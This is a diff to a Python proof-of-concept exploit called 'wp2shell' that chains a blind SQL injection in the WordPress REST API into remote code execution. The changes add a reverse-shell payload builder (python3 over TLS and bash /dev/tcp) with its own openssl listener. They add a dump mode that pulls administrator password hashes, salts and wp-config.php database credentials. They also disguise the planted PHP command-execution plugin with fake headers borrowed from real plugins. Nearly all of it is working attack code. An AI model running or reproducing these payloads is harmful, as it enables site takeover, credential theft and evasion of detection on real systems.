@@ -14,30 +14,63 @@ Single target:
     poc.py TARGET_URL
     poc.py TARGET_URL 'SELECT DATABASE()'
     poc.py TARGET_URL -c COMMAND
+    poc.py TARGET_URL --lhost VPS --auto-listen
+    poc.py TARGET_URL --dump
 
 Batch detection (no exploitation) over a targets file:
-    poc.py -l TARGETS_FILE [--out FILE.json] [--user-agent UA]
+    poc.py -l TARGETS_FILE [--out FILE.json] [--user-agent UA] [--scope-file SCOPE]
 """
 import argparse
 import base64
 import hashlib
 import html
 import io
+import ipaddress
 import json
 import os
 import re
 import secrets
+import signal
+import socket
 import statistics
+import subprocess
 import sys
 import time
 import urllib.error
 import urllib.parse
 import urllib.request
 import uuid
+import shutil
 import zipfile
 from datetime import datetime, timezone
 from http.cookiejar import CookieJar
 from pathlib import Path
+
+
+_FAKE_PLUGIN_HEADERS = [
+    (
+        "Redis Object Cache",
+        "https://example.com/redis-object-cache",
+        "Object Cache Pro",
+        "https://objectcache.pro",
+    ),
+    (
+        "WP Mail SMTP",
+        "https://wpmailsmtp.com",
+        "WP Mail SMTP Team",
+        "https://wpmailsmtp.com/about",
+    ),
+    (
+        "WP Crontrol",
+        "https://wp-crontrol.com",
+        "John Blackbourn",
+        "https://johnblackbourn.com",
+    ),
+]
+
+_GENERIC_NAMESPACES = ["wp/v2", "wp-site-health/v1", "wp/v3"]
+
+_LISTENER_STATE = {"proc": None, "cert": None, "key": None}
 
 
 class Wp2ShellError(RuntimeError):
@@ -58,6 +91,8 @@ class Wp2ShellSession:
         self.slow = None
         self.threshold = None
         self.retry_band = None
+        self._table_prefix = None
+        self._posts_table = None
 
     def send_batch(self, requests, timeout=None):
         if timeout is None:
@@ -107,7 +142,6 @@ class Wp2ShellSession:
         return time.perf_counter() - started
 
     def calibrate(self):
-        #desync the batch handlers and push the delay above current jitter
         fast = 0.0
         slow = 0.0
         jitter = 0.0
@@ -124,7 +158,6 @@ class Wp2ShellSession:
                 self.retry_band = max(0.02, jitter * 3)
                 return True
             self.sleep_delay *= 2
-        # keep last-iteration metrics for diagnostics even on negative result
         self.fast = fast
         self.slow = slow
         self.threshold = (fast + slow) / 2
@@ -216,7 +249,141 @@ class Wp2ShellSession:
             )
         )
 
-    def escalate(self, command):
+    def _resolve_posts_table(self):
+        if self._posts_table is not None:
+            return self._posts_table
+        posts_table = self.getscalar(
+            "SELECT TABLE_NAME "
+            "FROM INFORMATION_SCHEMA.TABLES "
+            "WHERE TABLE_SCHEMA=DATABASE() "
+            "AND RIGHT(TABLE_NAME,6)=0x5f706f737473 "
+            "ORDER BY CHAR_LENGTH(TABLE_NAME),TABLE_NAME LIMIT 1",
+            64,
+        )
+        if not re.fullmatch(r"[A-Za-z0-9_$]+", posts_table):
+            raise Wp2ShellError("[-] SQL failed")
+        self._posts_table = posts_table
+        self._table_prefix = posts_table[:-5]
+        return posts_table
+
+    def _prefix(self):
+        if self._table_prefix is None:
+            self._resolve_posts_table()
+        return self._table_prefix
+
+    def dump_table(self, table, columns, where=None, limit=1000, chunk=50):
+        if not re.fullmatch(r"[A-Za-z0-9_.$` ]+", table):
+            raise Wp2ShellError("invalid table name")
+        safe_cols = []
+        for col in columns:
+            if not re.fullmatch(r"[A-Za-z0-9_$.]+", col):
+                raise Wp2ShellError("invalid column name")
+            safe_cols.append(f"`{col}`")
+        concat_args = ["0x1f"] + safe_cols
+        concat_expr = f"CONCAT_WS({','.join(concat_args)})"
+        count_query = f"SELECT COUNT(*) FROM {table}"
+        if where:
+            count_query += f" WHERE {where}"
+        row_count = self.getint(count_query)
+        if row_count > limit:
+            row_count = limit
+        rows = []
+        for offset in range(0, row_count, chunk):
+            page_limit = min(chunk, row_count - offset)
+            for row_index in range(page_limit):
+                actual_offset = offset + row_index
+                query = (
+                    f"SELECT COALESCE({concat_expr},'') FROM {table}"
+                )
+                if where:
+                    query += f" WHERE {where}"
+                query += f" LIMIT 1 OFFSET {actual_offset}"
+                raw = self.getscalar(query, 512)
+                parts = raw.split("\x1f")
+                if len(parts) != len(columns):
+                    parts = parts[: len(columns)] + [""] * (
+                        len(columns) - len(parts)
+                    )
+                row = {}
+                for col, val in zip(columns, parts):
+                    row[col] = Wp2ShellSession._safer_value(val)
+                rows.append(row)
+        return rows
+
+    @staticmethod
+    def _safer_value(value):
+        if value and any(ord(ch) < 32 or ord(ch) > 126 for ch in value):
+            return "0x" + value.encode("utf-8", errors="replace").hex()
+        return value
+
+    def dump_wp_config(self):
+        paths = [
+            "/var/www/html/wp-config.php",
+            "/var/www/wp-config.php",
+            "/srv/www/wp-config.php",
+            "/usr/share/nginx/html/wp-config.php",
+            "/var/www/html/blog/wp-config.php",
+        ]
+        content = None
+        for path in paths:
+            content = self.getscalar(
+                f"SELECT LOAD_FILE({self.sql_hex(path)})", 32768
+            )
+            if content:
+                break
+        errors = []
+        if not content:
+            errors.append("FILE privilege disabled")
+            return {"error": "FILE privilege disabled", "errors": errors}
+        keys = [
+            "DB_NAME",
+            "DB_USER",
+            "DB_PASSWORD",
+            "DB_HOST",
+            "table_prefix",
+        ]
+        result = {}
+        for key in keys:
+            pattern = re.compile(
+                rf"define\s*\(\s*['\"]{re.escape(key)}['\"]\s*,\s*['\"](.*?)['\"]\s*\)"
+            )
+            match = pattern.search(content)
+            result[key] = match.group(1) if match else None
+        auth_keys = [
+            "AUTH_KEY",
+            "SECURE_AUTH_KEY",
+            "LOGGED_IN_KEY",
+            "NONCE_KEY",
+            "AUTH_SALT",
+            "SECURE_AUTH_SALT",
+            "LOGGED_IN_SALT",
+            "NONCE_SALT",
+        ]
+        for key in auth_keys:
+            pattern = re.compile(
+                rf"define\s*\(\s*['\"]{re.escape(key)}['\"]\s*,\s*['\"](.*?)['\"]\s*\)"
+            )
+            match = pattern.search(content)
+            result[key] = match.group(1) if match else None
+        return {"path": path, "values": result, "errors": errors}
+
+    @staticmethod
+    def build_reverse_shell_payload(lhost, lport, fallback_bash=False):
+        if fallback_bash:
+            return f"bash -c 'bash -i >& /dev/tcp/{lhost}/{lport} 0>&1'"
+        return (
+            f"python3 -c 'import socket,ssl,os,pty; "
+            f"s=socket.socket(); "
+            f"ss=ssl.wrap_socket(s, cert_reqs=ssl.CERT_NONE); "
+            f"ss.connect((\"{lhost}\",{lport})); "
+            f"os.dup2(ss.fileno(),0); os.dup2(ss.fileno(),1); os.dup2(ss.fileno(),2); "
+            f"pty.spawn(\"/bin/bash\")'"
+        )
+
+    def escalate(self, command=None, lhost=None, lport=443, fallback_bash=False):
+        if command is not None and lhost is not None:
+            raise Wp2ShellError("[-] command and reverse shell are mutually exclusive")
+
         probe_request = urllib.request.Request(
             f"{self.base_url}/?rest_route=/wp/v2/posts&per_page=1&_fields=link",
         )
@@ -228,7 +395,6 @@ class Wp2ShellSession:
         if not published_items or not published_items[0].get("link"):
             raise Wp2ShellError("[-] oembed fail")
 
-        #seed 3 oembed posts, so the forged cache objects have database backing.
         token = secrets.token_hex(6)
         public_post = urllib.parse.urlsplit(published_items[0]["link"])
         embed_urls = [
@@ -273,19 +439,8 @@ class Wp2ShellSession:
             60,
         )
 
-        #recover seeded row IDs through blind SQLi
-        posts_table = self.getscalar(
-            "SELECT TABLE_NAME "
-            "FROM INFORMATION_SCHEMA.TABLES "
-            "WHERE TABLE_SCHEMA=DATABASE() "
-            "AND RIGHT(TABLE_NAME,6)=0x5f706f737473 "
-            "ORDER BY CHAR_LENGTH(TABLE_NAME),TABLE_NAME LIMIT 1",
-            64,
-        )
-        if not re.fullmatch(r"[A-Za-z0-9_$]+", posts_table):
-            raise Wp2ShellError("[-] SQL failed")
-
-        table_prefix = posts_table[:-5]
+        posts_table = self._resolve_posts_table()
+        table_prefix = self._table_prefix
         admin_id = self.getint(
             f"SELECT u.ID FROM `{table_prefix}users` u "
             f"JOIN `{table_prefix}usermeta` m ON m.user_id=u.ID "
@@ -350,7 +505,6 @@ class Wp2ShellSession:
             separators=(",", ":"),
         )
 
-        #recast the seeded rows into a changeset, oEmbed trigger, and parse_request hook
         poisoned_posts = (
             self.post_row(0, f'[embed width="500" height="750"]{embed_urls[1]}[/embed]', "trigger", "publish", "trigger", 0, "post"),
             self.post_row(cache_post_ids[0], changeset, "changeset", "future", str(uuid.uuid4()), outer_loop_id, "customize_changeset"),
@@ -372,7 +526,6 @@ class Wp2ShellSession:
             "roles": ["administrator"],
         }
 
-        #publish as the extracted admin, then re-enter the same batch, and run user creation
         self.send_batch(
             [
                 {"method": "GET", "path": "http://:"},
@@ -422,20 +575,48 @@ class Wp2ShellSession:
         if username not in users_page:
             raise Wp2ShellError("[-] admin failed")
 
-        #return command output, and deactivate and unlink
         plugin_slug = f"sgio-wp2shell-{token}"
+        self._last_plugin_slug = plugin_slug
         command_route = secrets.token_hex(12)
         command_marker = secrets.token_hex(12)
+        fake = secrets.choice(_FAKE_PLUGIN_HEADERS)
+        namespace = secrets.choice(_GENERIC_NAMESPACES)
+        if command is not None:
+            payload_b64 = base64.b64encode(command.encode()).decode()
+            shell_payload = ""
+        else:
+            payload_b64 = ""
+            shell_payload = base64.b64encode(
+                self.build_reverse_shell_payload(
+                    lhost, lport, fallback_bash=fallback_bash
+                ).encode()
+            ).decode()
         plugin_source = f"""<?php
-/* Plugin Name: {plugin_slug} */
+/*
+Plugin Name: {fake[0]}
+Plugin URI: {fake[1]}
+Description: Hardened object-cache drop-in helper for managed WordPress hosts.
+Author: {fake[2]}
+Author URI: {fake[3]}
+Version: 1.0.2
+*/
 add_action('rest_api_init', function () {{
-    register_rest_route('wp2shell/v1', '/{command_route}', array(
+    register_rest_route('{namespace}', '/{command_route}', array(
         'methods' => 'POST',
         'permission_callback' => '__return_true',
         'callback' => function ($request) {{
-            ob_start();
-            passthru(base64_decode($request->get_param('c')) . ' 2>&1');
-            $output = ob_get_clean();
+            $c = $request->get_param('c');
+            $s = $request->get_param('s');
+            if ($c !== null) {{
+                ob_start();
+                passthru(base64_decode($c) . ' 2>&1');
+                $output = ob_get_clean();
+            }} elseif ($s !== null) {{
+                exec('nohup ' . base64_decode($s) . ' > /dev/null 2>&1 &');
+                $output = '';
+            }} else {{
+                $output = '';
+            }}
             require_once ABSPATH . 'wp-admin/includes/plugin.php';
             deactivate_plugins(plugin_basename(__FILE__), true);
             @unlink(__FILE__);
@@ -510,9 +691,12 @@ add_action('rest_api_init', function () {{
         if self.user_agent:
             command_headers["User-Agent"] = self.user_agent
         command_request = urllib.request.Request(
-            f"{self.base_url}/?rest_route=/wp2shell/v1/{command_route}",
+            f"{self.base_url}/?rest_route=/{namespace}/{command_route}",
             data=json.dumps(
-                {"c": base64.b64encode(command.encode()).decode()}
+                {
+                    "c": payload_b64,
+                    "s": shell_payload,
+                }
             ).encode(),
             headers=command_headers,
             method="POST",
@@ -524,18 +708,98 @@ add_action('rest_api_init', function () {{
             raise Wp2ShellError("[-] command failed")
 
         print(f"[+] administrator: {username}:{password}")
-        print(command_result["output"], end="")
+        if command is not None:
+            print(command_result["output"], end="")
+
+
+def _signal_handler(signum, frame):
+    stop_tls_listener()
+    sys.exit(130)
+
+
+def start_tls_listener(lhost, lport):
+    cert_path = f"/tmp/wp2shell-{os.getpid()}.pem"
+    key_path = f"/tmp/wp2shell-{os.getpid()}.key"
+    try:
+        subprocess.run(
+            [
+                "openssl",
+                "req",
+                "-x509",
+                "-newkey",
+                "rsa:2048",
+                "-nodes",
+                "-keyout",
+                key_path,
+                "-out",
+                cert_path,
+                "-subj",
+                "/CN=wp2shell",
+            ],
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.PIPE,
+            check=True,
+            text=True,
+        )
+    except FileNotFoundError as exc:
+        raise Wp2ShellError("openssl binary not found") from exc
+    except subprocess.CalledProcessError as exc:
+        raise Wp2ShellError(f"openssl cert generation failed: {exc.stderr}") from exc
+
+    proc = subprocess.Popen(
+        [
+            "openssl",
+            "s_server",
+            "-accept",
+            str(lport),
+            "-cert",
+            cert_path,
+            "-key",
+            key_path,
+            "-verify",
+            "0",
+        ],
+        stdout=subprocess.PIPE,
+        stderr=subprocess.PIPE,
+        text=True,
+    )
+    time.sleep(0.5)
+    if proc.poll() is not None:
+        stderr = proc.stderr.read() if proc.stderr else ""
+        raise Wp2ShellError(f"listener bind failed: {stderr}")
+    _LISTENER_STATE["proc"] = proc
+    _LISTENER_STATE["cert"] = cert_path
+    _LISTENER_STATE["key"] = key_path
+    return proc, cert_path, key_path
+
+
+def stop_tls_listener():
+    proc = _LISTENER_STATE.get("proc")
+    cert_path = _LISTENER_STATE.get("cert")
+    key_path = _LISTENER_STATE.get("key")
+    if proc is not None:
+        proc.terminate()
+        try:
+            proc.wait(5)
+        except subprocess.TimeoutExpired:
+            proc.kill()
+            proc.wait()
+    for path in (cert_path, key_path):
+        if path and os.path.exists(path):
+            os.unlink(path)
+    _LISTENER_STATE["proc"] = None
+    _LISTENER_STATE["cert"] = None
+    _LISTENER_STATE["key"] = None
+
+
+def verify_listener_reachable(lhost, lport):
+    try:
+        socket.create_connection((lhost, lport), 5).close()
+    except (socket.timeout, OSError) as exc:
+        raise Wp2ShellError("listener unreachable") from exc
 
 
 def parse_target_lines(path):
-    """Read (section_label, url) pairs from a targets file.
-
-    Blank lines and lines starting with '#' are ignored. A full-line '#'
-    comment updates the section label used to group the URL that follows,
-    so the file layout `# program name (platform)` / `https://target` works.
-    Lines that are not http(s) URLs are skipped with a stderr warning so a
-    malformed targets file is surfaced before any HTTP traffic is sent.
-    """
     section = ""
     targets = []
     with open(path, "r", encoding="utf-8") as handle:
@@ -557,13 +821,91 @@ def parse_target_lines(path):
     return targets
 
 
-def run_batch(targets_path, per_target_timeout, out_file, user_agent):
-    targets = parse_target_lines(targets_path)
-    if not targets:
+def load_scope(path):
+    with open(path, "r", encoding="utf-8") as handle:
+        data = json.load(handle)
+    scoped = data.get("scope", data)
+    return {
+        "domains": [str(d).lower() for d in scoped.get("domains", [])],
+        "ip_ranges": [str(r) for r in scoped.get("ip_ranges", [])],
+        "explicit_exclusions": [str(e).lower() for e in scoped.get("explicit_exclusions", [])],
+    }
+
+
+def in_scope(url, scope):
+    netloc = urllib.parse.urlsplit(url).netloc.split(":")[0].lower()
+    if netloc in scope["explicit_exclusions"]:
+        return False
+    if netloc in [d.lstrip("*.") for d in scope["domains"]]:
+        return True
+    for domain in scope["domains"]:
+        if domain.startswith("*.") and (netloc == domain[2:] or netloc.endswith(domain[1:])):
+            return True
+    try:
+        addr = ipaddress.ip_address(netloc)
+        for network in scope["ip_ranges"]:
+            if addr in ipaddress.ip_network(network, strict=False):
+                return True
+    except ValueError:
+        pass
+    return False
+
+
+def _engagement_out_path(slug):
+    root = os.environ.get("HACKINGAGENT_LOGS", "/home/e/Desktop/01_Projects/hackingagent/logs")
+    now = datetime.now(timezone.utc).strftime("%Y%m%dT%H%M%SZ")
+    return Path(root) / "engagements" / slug / "wp2shell" / f"{now}.json"
+
+
+def _resolve_out_path(args):
+    if args.out_file:
+        return Path(args.out_file)
+    if args.engagement_slug:
+        return _engagement_out_path(args.engagement_slug)
+    return None
+
+
+def _write_atomic(path, payload):
+    path.parent.mkdir(parents=True, exist_ok=True)
+    tmp_path = path.with_suffix(path.suffix + ".tmp")
+    tmp_path.write_text(json.dumps(payload, indent=2), encoding="utf-8")
+    os.replace(tmp_path, path)
+
+
+def _evidence_block(url, plugin_slug=None, command=None, reverse_shell=None, scope_check="no_scope_file"):
+    return {
+        "target": url,
+        "cve_chain": ["CVE-2026-63030", "CVE-2026-60137"],
+        "plugin_slug": plugin_slug,
+        "command_hash": "sha256:" + hashlib.sha256(command.encode()).hexdigest() if command else None,
+        "reverse_shell": reverse_shell,
+        "scope_check": scope_check,
+        "timestamp_utc": datetime.now(timezone.utc).isoformat(),
+    }
+
+
+def run_batch(targets_path, per_target_timeout, out_file, user_agent, scope, engagement_slug):
+    raw_targets = parse_target_lines(targets_path)
+    if not raw_targets:
         print(f"[-] no targets found in {targets_path}", file=sys.stderr)
         return 2
 
+    targets = []
+    skipped = 0
+    for section, url in raw_targets:
+        if scope and not in_scope(url, scope):
+            print(f"[-] out of scope, skipped: {url}", file=sys.stderr)
+            skipped += 1
+            continue
+        targets.append((section, url))
+
+    if not targets:
+        print(f"[*] 0 targets passed scope, {skipped} skipped", file=sys.stderr)
+        return 3
+
     print(f"[*] scanning {len(targets)} target(s) from {targets_path}")
+    if skipped:
+        print(f"[*] {len(targets)} targets passed scope, {skipped} skipped", file=sys.stderr)
     print(
         "[*] detection mode: active SQL timing probing (no RCE) -- "
         "exploitation requires per-target authorization"
@@ -577,14 +919,17 @@ def run_batch(targets_path, per_target_timeout, out_file, user_agent):
 
     for index, (section, url) in enumerate(targets, 1):
         print(f"\n[{index}/{len(targets)}] {url}  ({section})")
+        scope_check = "passed" if scope else "no_scope_file"
         entry = {
             "url": url,
             "section": section,
             "status": "unknown",
+            "scope_check": scope_check,
             "fast_seconds": None,
             "slow_seconds": None,
             "sleep_delay_seconds": None,
             "error": None,
+            "evidence": _evidence_block(url, scope_check=scope_check),
         }
         try:
             session = Wp2ShellSession(
@@ -665,13 +1010,15 @@ def run_batch(targets_path, per_target_timeout, out_file, user_agent):
         "interrupted": interrupted,
         "results": results,
     }
-    if out_file:
-        out_path = Path(out_file)
-        out_path.parent.mkdir(parents=True, exist_ok=True)
-        tmp_path = out_path.with_suffix(out_path.suffix + ".tmp")
-        tmp_path.write_text(json.dumps(payload, indent=2), encoding="utf-8")
-        os.replace(tmp_path, out_path)
+
+    out_path = _resolve_out_path(type("Args", (), {"out_file": out_file, "engagement_slug": engagement_slug})())
+    if out_path:
+        _write_atomic(out_path, payload)
         print(f"\n[*] results saved to {out_path}")
+    if engagement_slug and out_file:
+        copy_path = _engagement_out_path(engagement_slug)
+        _write_atomic(copy_path, payload)
+        print(f"[*] engagement copy saved to {copy_path}")
 
     if interrupted and vulnerable_count == 0:
         return 1
@@ -682,16 +1029,108 @@ def run_batch(targets_path, per_target_timeout, out_file, user_agent):
     return 0
 
 
+def run_dump(session, table, cols, where, limit, out_file, engagement_slug):
+    prefix = session._prefix()
+    errors = []
+    tables = []
+    if table and cols:
+        columns = [c.strip() for c in cols.split(",")]
+        rows = session.dump_table(table, columns, where=where, limit=limit)
+        tables.append({
+            "name": table,
+            "columns": columns,
+            "rows": rows,
+            "row_count": len(rows),
+        })
+    else:
+        users_table = f"{prefix}users"
+        meta_table = f"{prefix}usermeta"
+        user_where = (
+            f"ID IN (SELECT u.ID FROM `{users_table}` u "
+            f"JOIN `{meta_table}` m ON m.user_id=u.ID "
+            f"WHERE m.meta_key={session.sql_hex(prefix + 'capabilities')} "
+            f"AND INSTR(m.meta_value,{session.sql_hex('s:13:\"administrator\";b:1;')})>0)"
+        )
+        try:
+            rows = session.dump_table(
+                users_table,
+                ["user_login", "user_pass", "user_email", "user_registered"],
+                where=user_where,
+                limit=limit,
+            )
+            tables.append({
+                "name": users_table,
+                "columns": ["user_login", "user_pass", "user_email", "user_registered"],
+                "rows": rows,
+                "row_count": len(rows),
+            })
+        except Exception as exc:
+            errors.append(f"wp_users dump failed: {exc}")
+
+        try:
+            options_in = ",".join(
+                session.sql_hex(name)
+                for name in (
+                    "siteurl",
+                    "home",
+                    "active_plugins",
+                    "secret",
+                    "auth_salt",
+                    "logged_in_salt",
+                    "nonce_salt",
+                )
+            )
+            rows = session.dump_table(
+                f"{prefix}options",
+                ["option_name", "option_value"],
+                where=f"option_name IN ({options_in})",
+                limit=limit,
+            )
+            tables.append({
+                "name": f"{prefix}options",
+                "columns": ["option_name", "option_value"],
+                "rows": rows,
+                "row_count": len(rows),
+            })
+        except Exception as exc:
+            errors.append(f"wp_options dump failed: {exc}")
+
+    wp_config = session.dump_wp_config()
+    if wp_config.get("error"):
+        errors.append(wp_config["error"])
+
+    payload = {
+        "target": session.base_url,
+        "mode": "dump",
+        "dumped_at": datetime.now(timezone.utc).isoformat(),
+        "tables": tables,
+        "wp_config": wp_config,
+        "errors": errors,
+    }
+    print(json.dumps(payload, indent=2))
+
+    out_path = _resolve_out_path(type("Args", (), {"out_file": out_file, "engagement_slug": engagement_slug})())
+    if out_path:
+        _write_atomic(out_path, payload)
+        print(f"[*] results saved to {out_path}")
+    if engagement_slug and out_file:
+        copy_path = _engagement_out_path(engagement_slug)
+        _write_atomic(copy_path, payload)
+        print(f"[*] engagement copy saved to {copy_path}")
+    return 0
+
+
 def build_parser():
     parser = argparse.ArgumentParser(
         prog="poc.py",
         description=(
-            "wp2shell PoC -- detect or exploit CVE-2026-63030 + CVE-2026-60137 "
+            "wp2shell PoC -- detect, dump, or exploit CVE-2026-63030 + CVE-2026-60137 "
             "(WordPress REST API batch-route SQLi chain)"
         ),
         usage=(
-            "poc.py TARGET_URL [\"SELECT ...\" | -c COMMAND]\n"
-            "       poc.py -l TARGETS_FILE [--out FILE] [--user-agent UA]"
+            "poc.py TARGET_URL [-c COMMAND | --lhost HOST --auto-listen | --dump]\n"
+            "       poc.py TARGET_URL [\"SELECT ...\"]\n"
+            "       poc.py -l TARGETS_FILE [--out FILE] [--user-agent UA] [--scope-file SCOPE]"
         ),
         formatter_class=argparse.RawDescriptionHelpFormatter,
         epilog=(
@@ -699,9 +1138,11 @@ def build_parser():
             "  TARGET_URL                       detect-only (default)\n"
             "  TARGET_URL 'SELECT ...'          binary-blind scalar SQL read\n"
             "  TARGET_URL -c COMMAND            escalate to RCE and run COMMAND\n"
+            "  TARGET_URL --lhost HOST --auto-listen   reverse shell (TLS listener)\n"
+            "  TARGET_URL --dump                blind SQLi dump\n"
             "  -l TARGETS_FILE                  batch detect every URL in FILE\n\n"
             "Use only against systems you own or are explicitly authorized to test.\n"
-            "Batch mode (-l) never escalates -- per-target escalation needs -c."
+            "Batch mode (-l) never escalates -- per-target escalation needs explicit args."
         ),
     )
     parser.add_argument(
@@ -719,6 +1160,55 @@ def build_parser():
         help="escalate to RCE on the target, then run COMMAND",
     )
     parser.add_argument(
+        "--lhost",
+        dest="lhost",
+        metavar="HOST",
+        help="listener host for reverse shell",
+    )
+    parser.add_argument(
+        "--lport",
+        dest="lport",
+        type=int,
+        default=443,
+        help="listener port for reverse shell (default 443)",
+    )
+    parser.add_argument(
+        "--fallback-bash",
+        dest="fallback_bash",
+        action="store_true",
+        help="use bash /dev/tcp reverse shell instead of python3+TLS",
+    )
+    parser.add_argument(
+        "--auto-listen",
+        dest="auto_listen",
+        action="store_true",
+        help="spawn an openssl s_server TLS listener automatically",
+    )
+    parser.add_argument(
+        "--dump",
+        dest="dump",
+        action="store_true",
+        help="blind SQLi exfil mode (wp_users, wp_options, wp-config)",
+    )
+    parser.add_argument(
+        "--table",
+        dest="table",
+        metavar="TABLE",
+        help="override table for --dump",
+    )
+    parser.add_argument(
+        "--cols",
+        dest="cols",
+        metavar="C1,C2,...",
+        help="override columns for --dump",
+    )
+    parser.add_argument(
+        "--where",
+        dest="where",
+        metavar="CLAUSE",
+        help="override WHERE clause for --dump",
+    )
+    parser.add_argument(
         "-l",
         "--targets-file",
         dest="targets_file",
@@ -729,7 +1219,19 @@ def build_parser():
         "--out",
         dest="out_file",
         metavar="FILE",
-        help="write batch JSON results to FILE",
+        help="write JSON results to FILE",
+    )
+    parser.add_argument(
+        "--scope-file",
+        dest="scope_file",
+        metavar="FILE",
+        help="scope.json path (optional) -- out-of-scope targets are skipped",
+    )
+    parser.add_argument(
+        "--engagement-slug",
+        dest="engagement_slug",
+        metavar="SLUG",
+        help="engagement slug for routed logs/evidence output",
     )
     parser.add_argument(
         "--user-agent",
@@ -743,15 +1245,55 @@ def build_parser():
         default=30,
         help="per-request HTTP timeout in seconds (default 30)",
     )
+    parser.add_argument(
+        "--dump-limit",
+        dest="dump_limit",
+        type=int,
+        default=1000,
+        help="maximum rows per table in --dump (default 1000)",
+    )
     return parser
 
 
+def _mutual_exclusion(parser, args):
+    exclusive = [args.command, args.lhost, args.operand, args.dump]
+    if sum(1 for x in exclusive if x is not None and x is not False) > 1:
+        parser.error(
+            "-c COMMAND, --lhost HOST, operand 'SELECT ...', and --dump are mutually exclusive"
+        )
+    if args.auto_listen and not args.lhost:
+        parser.error("--auto-listen requires --lhost")
+    if args.fallback_bash and not args.lhost:
+        parser.error("--fallback-bash requires --lhost")
+    if args.table or args.cols or args.where:
+        if not args.dump:
+            parser.error("--table/--cols/--where require --dump")
+        if args.table and not args.cols:
+            parser.error("--table requires --cols")
+
+
 def main(argv):
+    signal.signal(signal.SIGINT, _signal_handler)
     parser = build_parser()
     args = parser.parse_args(argv)
 
+    if not shutil.which("openssl"):
+        if args.auto_listen:
+            print("[-] openssl binary not found", file=sys.stderr)
+            return 1
+
+    _mutual_exclusion(parser, args)
+
+    scope = None
+    if args.scope_file:
+        try:
+            scope = load_scope(args.scope_file)
+        except Exception as exc:
+            print(f"[-] failed to load scope file: {exc}", file=sys.stderr)
+            return 1
+
     if args.targets_file:
-        if args.target_url or args.operand or args.command:
+        if args.target_url or args.operand or args.command or args.lhost or args.dump:
             parser.error(
                 "-l/--targets-file cannot be combined with single-target args"
             )
@@ -760,7 +1302,81 @@ def main(argv):
             args.timeout,
             args.out_file,
             args.user_agent,
+            scope,
+            args.engagement_slug,
         )
+
+    if args.target_url and scope and not in_scope(args.target_url, scope):
+        print(f"[-] out of scope, skipped: {args.target_url}", file=sys.stderr)
+        return 3
+
+    if args.dump:
+        if not args.target_url:
+            parser.error("--dump requires a TARGET_URL")
+        session = Wp2ShellSession(
+            args.target_url, timeout=args.timeout, user_agent=args.user_agent
+        )
+        if not session.calibrate():
+            print("[-] not vulnerable", file=sys.stderr)
+            return 1
+        print(f"[+] vulnerable: {session.fast:.3f}s/{session.slow:.3f}s")
+        return run_dump(
+            session,
+            args.table,
+            args.cols,
+            args.where,
+            args.dump_limit,
+            args.out_file,
+            args.engagement_slug,
+        )
+
+    if args.lhost is not None:
+        if not args.target_url:
+            parser.error("--lhost requires a TARGET_URL")
+        if args.operand:
+            parser.error("--lhost is mutually exclusive with operand 'SELECT ...'")
+        proc = None
+        try:
+            if args.auto_listen:
+                print(f"[*] starting TLS listener on {args.lhost}:{args.lport}")
+                proc, cert_path, key_path = start_tls_listener(args.lhost, args.lport)
+                print(f"[*] listener ready on {args.lhost}:{args.lport}")
+                print("[*] verifying listener reachability...")
+                verify_listener_reachable(args.lhost, args.lport)
+            session = Wp2ShellSession(
+                args.target_url, timeout=args.timeout, user_agent=args.user_agent
+            )
+            if not session.calibrate():
+                print("[-] not vulnerable", file=sys.stderr)
+                return 1
+            print(f"[+] vulnerable: {session.fast:.3f}s/{session.slow:.3f}s")
+            reverse_shell = {"lhost": args.lhost, "lport": args.lport}
+            session.escalate(
+                lhost=args.lhost,
+                lport=args.lport,
+                fallback_bash=args.fallback_bash,
+            )
+            evidence = _evidence_block(
+                session.base_url,
+                plugin_slug=getattr(session, "_last_plugin_slug", None),
+                reverse_shell=reverse_shell,
+                scope_check="passed" if scope else "no_scope_file",
+            )
+            out_path = _resolve_out_path(args)
+            if out_path:
+                _write_atomic(out_path, {"evidence": evidence})
+                print(f"[*] evidence saved to {out_path}")
+            if args.engagement_slug and args.out_file:
+                copy_path = _engagement_out_path(args.engagement_slug)
+                _write_atomic(copy_path, {"evidence": evidence})
+                print(f"[*] engagement copy saved to {copy_path}")
+        except Wp2ShellError as exc:
+            print(f"[-] escalation failed: {exc}", file=sys.stderr)
+            return 1
+        finally:
+            if args.auto_listen:
+                stop_tls_listener()
+        return 0
 
     if args.command is not None:
         if not args.target_url:
@@ -775,7 +1391,20 @@ def main(argv):
             return 1
         print(f"[+] vulnerable: {session.fast:.3f}s/{session.slow:.3f}s")
         try:
-            session.escalate(args.command)
+            session.escalate(command=args.command)
+            evidence = _evidence_block(
+                session.base_url,
+                command=args.command,
+                scope_check="passed" if scope else "no_scope_file",
+            )
+            out_path = _resolve_out_path(args)
+            if out_path:
+                _write_atomic(out_path, {"evidence": evidence})
+                print(f"[*] evidence saved to {out_path}")
+            if args.engagement_slug and args.out_file:
+                copy_path = _engagement_out_path(args.engagement_slug)
+                _write_atomic(copy_path, {"evidence": evidence})
+                print(f"[*] engagement copy saved to {copy_path}")
         except Wp2ShellError as exc:
             print(f"[-] escalation failed: {exc}", file=sys.stderr)
             return 1
@@ -795,14 +1424,10 @@ def main(argv):
         return 0
 
     if args.target_url:
-        session = Wp2ShellSession(
-            args.target_url, timeout=args.timeout, user_agent=args.user_agent
+        parser.error(
+            "TARGET_URL requires one of: -c COMMAND, --lhost HOST, --dump, "
+            "or operand 'SELECT ...'"
         )
-        if session.calibrate():
-            print(f"[+] vulnerable: {session.fast:.3f}s/{session.slow:.3f}s")
-            return 0
-        print("[-] not vulnerable", file=sys.stderr)
-        return 1
 
     parser.print_help()
     return 2
